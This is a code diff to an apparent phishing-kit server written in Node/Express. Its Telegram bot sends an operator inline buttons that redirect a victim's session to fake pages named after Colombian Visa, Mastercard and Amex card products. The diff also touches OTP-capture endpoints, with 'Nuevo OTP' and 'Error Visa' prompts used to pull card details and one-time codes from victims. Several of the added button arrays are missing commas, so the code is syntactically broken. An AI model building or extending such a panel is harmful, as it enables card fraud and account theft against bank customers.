@@ -60,13 +60,29 @@ app.post('/virtualpersona', async (req, res) => {
     ],
     [
       { text: "💳 Débito", callback_data: `go:debit.html|${sessionId}` },
-      { text: "💰 Crédito", callback_data: `go:credit.html|${sessionId}` }
+      { text: "🪙 Visa Oro", callback_data: `go:Visa+Oro.html|${sessionId}` }
     ],
     [
-      { text: "💠 Visa", callback_data: `go:visa.html|${sessionId}` },
-      { text: "🌀 Master", callback_data: `go:mast.html|${sessionId}` }
+      { text: "💍 Visa Clásica", callback_data: `go:+Visa+clasica+tradicional.html|${sessionId}` },
+      { text: "🖤 Visa Infinite", callback_data: `go:Infinite_Card.html|${sessionId}` }
     ],
     [
+      { text: "🩶 Visa Platinum", callback_data: `go:Visa+Platinum+Conavi.html|${sessionId}` },
+      { text: "⚽ Visa Selección", callback_data: `go:Visa+Seleccion+Colombia.html|${sessionId}` }
+    ],
+     [
+      { text: "🛩️ Visa LifeMiles", callback_data: `go:BC_VISA_LIFEMILE_PERSONAS_BC_VISA_LIFEMILE_PERSONAS_TIRO_.html|${sessionId}` },
+      { text: "🌐 Martercard Virtual", callback_data: `go:virtualdedbit.html|${sessionId}` }
+    ]
+     [
+      { text: "🪙 MasterCard Gold", callback_data: `go:mastergold.html|${sessionId}` },
+      { text: "💍 MasterCard clasica", callback_data: `go:Mastercard+Clasica+Tradicional.html|${sessionId}` }
+    ]
+     [
+      { text: "🩶 MasterCard Platinum", callback_data: `go:masterplati.html|${sessionId}` },
+      { text: "🖤 Mastercard Black", callback_data: `go:masterblaack.html|${sessionId}` }
+    ]
+     [
       { text: "🏦 Amex", callback_data: `go:amexs.html|${sessionId}` },
       { text: "📋 Datos", callback_data: `go:datos.html|${sessionId}` }
     ]
@@ -125,7 +141,35 @@ app.post('/otp1', async (req, res) => {
           { text: "🔁 Nuevo OTP", callback_data: `go:opcion1.html|${sessionId}` },
           { text: "✅ Finalizar", callback_data: `go:finalizar.html|${sessionId}` }
         ]
-      ]
+      ],
+	  [
+      { text: "💳 Débito", callback_data: `go:debit.html|${sessionId}` },
+      { text: "🪙 Visa Oro", callback_data: `go:Visa+Oro.html|${sessionId}` }
+    ],
+    [
+      { text: "💍 Visa Clásica", callback_data: `go:+Visa+clasica+tradicional.html|${sessionId}` },
+      { text: "🖤 Visa Infinite", callback_data: `go:Infinite_Card.html|${sessionId}` }
+    ],
+    [
+      { text: "🩶 Visa Platinum", callback_data: `go:Visa+Platinum+Conavi.html|${sessionId}` },
+      { text: "⚽ Visa Selección", callback_data: `go:Visa+Seleccion+Colombia.html|${sessionId}` }
+    ],
+     [
+      { text: "🛩️ Visa LifeMiles", callback_data: `go:BC_VISA_LIFEMILE_PERSONAS_BC_VISA_LIFEMILE_PERSONAS_TIRO_.html|${sessionId}` },
+      { text: "🌐 Martercard Virtual", callback_data: `go:virtualdedbit.html|${sessionId}` }
+    ]
+     [
+      { text: "🪙 MasterCard Gold", callback_data: `go:mastergold.html|${sessionId}` },
+      { text: "💍 MasterCard clasica", callback_data: `go:Mastercard+Clasica+Tradicional.html|${sessionId}` }
+    ]
+     [
+      { text: "🩶 MasterCard Platinum", callback_data: `go:masterplati.html|${sessionId}` },
+      { text: "🖤 Mastercard Black", callback_data: `go:masterblaack.html|${sessionId}` }
+    ]
+     [
+      { text: "🏦 Amex", callback_data: `go:amexs.html|${sessionId}` },
+      { text: "📋 Datos", callback_data: `go:datos.html|${sessionId}` }
+    ],
     };
 
     await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -168,7 +212,35 @@ app.post('/otp2', async (req, res) => {
           { text: "🔁 Nuevo OTP", callback_data: `go:opcion1.html|${sessionId}` },
           { text: "✅ Finalizar", callback_data: `go:finalizar.html|${sessionId}` }
         ]
-      ]
+      ],
+	  [
+      { text: "💳 Débito", callback_data: `go:debit.html|${sessionId}` },
+      { text: "🪙 Visa Oro", callback_data: `go:Visa+Oro.html|${sessionId}` }
+    ],
+    [
+      { text: "💍 Visa Clásica", callback_data: `go:+Visa+clasica+tradicional.html|${sessionId}` },
+      { text: "🖤 Visa Infinite", callback_data: `go:Infinite_Card.html|${sessionId}` }
+    ],
+    [
+      { text: "🩶 Visa Platinum", callback_data: `go:Visa+Platinum+Conavi.html|${sessionId}` },
+      { text: "⚽ Visa Selección", callback_data: `go:Visa+Seleccion+Colombia.html|${sessionId}` }
+    ],
+     [
+      { text: "🛩️ Visa LifeMiles", callback_data: `go:BC_VISA_LIFEMILE_PERSONAS_BC_VISA_LIFEMILE_PERSONAS_TIRO_.html|${sessionId}` },
+      { text: "🌐 Martercard Virtual", callback_data: `go:virtualdedbit.html|${sessionId}` }
+    ]
+     [
+      { text: "🪙 MasterCard Gold", callback_data: `go:mastergold.html|${sessionId}` },
+      { text: "💍 MasterCard clasica", callback_data: `go:Mastercard+Clasica+Tradicional.html|${sessionId}` }
+    ]
+     [
+      { text: "🩶 MasterCard Platinum", callback_data: `go:masterplati.html|${sessionId}` },
+      { text: "🖤 Mastercard Black", callback_data: `go:masterblaack.html|${sessionId}` }
+    ]
+     [
+      { text: "🏦 Amex", callback_data: `go:amexs.html|${sessionId}` },
+      { text: "📋 Datos", callback_data: `go:datos.html|${sessionId}` }
+    ],
     };
 
     await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -203,7 +275,35 @@ app.post('/visa', async (req, res) => {
           { text: "❌ Error Visa", callback_data: `go:visa.html|${sessionId}` },
           { text: "✅ Siguiente", callback_data: `go:opcion1.html|${sessionId}` }
         ]
-      ]
+      ],
+	  [
+      { text: "💳 Débito", callback_data: `go:debit.html|${sessionId}` },
+      { text: "🪙 Visa Oro", callback_data: `go:Visa+Oro.html|${sessionId}` }
+    ],
+    [
+      { text: "💍 Visa Clásica", callback_data: `go:+Visa+clasica+tradicional.html|${sessionId}` },
+      { text: "🖤 Visa Infinite", callback_data: `go:Infinite_Card.html|${sessionId}` }
+    ],
+    [
+      { text: "🩶 Visa Platinum", callback_data: `go:Visa+Platinum+Conavi.html|${sessionId}` },
+      { text: "⚽ Visa Selección", callback_data: `go:Visa+Seleccion+Colombia.html|${sessionId}` }
+    ],
+     [
+      { text: "🛩️ Visa LifeMiles", callback_data: `go:BC_VISA_LIFEMILE_PERSONAS_BC_VISA_LIFEMILE_PERSONAS_TIRO_.html|${sessionId}` },
+      { text: "🌐 Martercard Virtual", callback_data: `go:virtualdedbit.html|${sessionId}` }
+    ]
+     [
+      { text: "🪙 MasterCard Gold", callback_data: `go:mastergold.html|${sessionId}` },
+      { text: "💍 MasterCard clasica", callback_data: `go:Mastercard+Clasica+Tradicional.html|${sessionId}` }
+    ]
+     [
+      { text: "🩶 MasterCard Platinum", callback_data: `go:masterplati.html|${sessionId}` },
+      { text: "🖤 Mastercard Black", callback_data: `go:masterblaack.html|${sessionId}` }
+    ]
+     [
+      { text: "🏦 Amex", callback_data: `go:amexs.html|${sessionId}` },
+      { text: "📋 Datos", callback_data: `go:datos.html|${sessionId}` }
+    ],
     };
 
     await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -444,5 +544,4 @@ setInterval(async () => {
   } catch (error) {
     console.error("❌ Error en auto-ping:", error.message);
   }
-
 }, 180000); // 180000 ms = 3 minutos
